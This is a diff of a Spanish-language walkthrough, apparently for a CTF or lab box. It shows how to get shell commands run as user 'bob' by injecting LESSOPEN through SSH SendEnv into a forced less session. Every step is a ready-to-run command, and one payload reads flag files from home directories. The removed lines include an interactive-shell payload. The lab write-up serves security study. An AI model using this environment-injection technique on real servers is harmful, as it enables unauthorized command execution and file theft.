@@ -80,24 +80,32 @@ Si en algún momento de la sesión de bob (manual o automático, por ejemplo un 
 que hace `less motd.txt`) se invoca `less`, lo que pusiste en `LESSOPEN` corre como shell.
 
 Por default `ssh` NO manda esas variables aunque el server las acepte — hay que pedírselo
-explícitamente con `SendEnv`:
+explícitamente con `SendEnv`.
+
+> Confirmado: conectar como `bob` te tira **directo** a un `less` interactivo forzado (ves
+> "The owls are not what they seem." y el prompt `(END)`), no hace falta disparar `less` a mano.
+> Dentro de ese `less`, el escape de shell clásico (`!bash` + Enter) no abrió una shell — mostró
+> la pantalla de ayuda, así que probablemente está deshabilitado (`LESSSECURE`). Por eso el
+> camino es `LESSOPEN`, no el bang-escape.
+
+Primero un diagnóstico mínimo para confirmar que la inyección de entorno realmente llega al
+server — si funciona, en vez del texto de los búhos vas a ver la salida de `id`:
 
 ```bash
 chmod 0600 bob_ecdsa
+export LESSOPEN='|/usr/bin/id #%s'
+ssh -p 2331 -i bob_ecdsa -o SendEnv="LESSOPEN LESSCLOSE LESSPIPE" bob@10.168.192.7
+```
+
+Si ves `uid=...(bob) gid=...`, confirmado — pasá al payload real:
+
+```bash
 export LESSOPEN='|/bin/sh -c "id; cat ~/*flag* 2>/dev/null; cat /home/*/*flag* 2>/dev/null" #%s'
 export LESSCLOSE='/bin/true'
 ssh -p 2331 -i bob_ecdsa -o SendEnv="LESSOPEN LESSCLOSE LESSPIPE" bob@10.168.192.7
 ```
 
-Si al conectar no pasa nada solo (es decir, nadie invoca `less` automáticamente al loguear),
-disparalo vos mismo contra cualquier archivo ya en esa misma sesión:
-
-```bash
-less /etc/hostname
-# el flag (o lo que haya hecho el payload) va a aparecer en la salida de less o antes de que abra
-```
-
-> El payload de `LESSOPEN` de arriba solo lee flags conocidos; si no aparece nada, cambiarlo por
-> algo más agresivo tipo `'|/bin/sh -c "bash -i >&2" #%s'` para intentar una shell interactiva, o
-> `'|/bin/sh -c "id > /tmp/poc; cat /tmp/poc" #%s'` para confirmar primero que el comando corre
-> antes de ir por el flag.
+Si en cambio seguís viendo "The owls are not what they seem." tal cual, la variable no está
+llegando — probar escribiendo `LESSOPEN` con doble pipe (`||` en vez de `|`, variante del
+formato que algunas versiones de `less` requieren) o revisar que `SendEnv` matchee contra
+`AcceptEnv LESS*` del lado server (puede que el patrón real sea más restrictivo que `LESS*`).
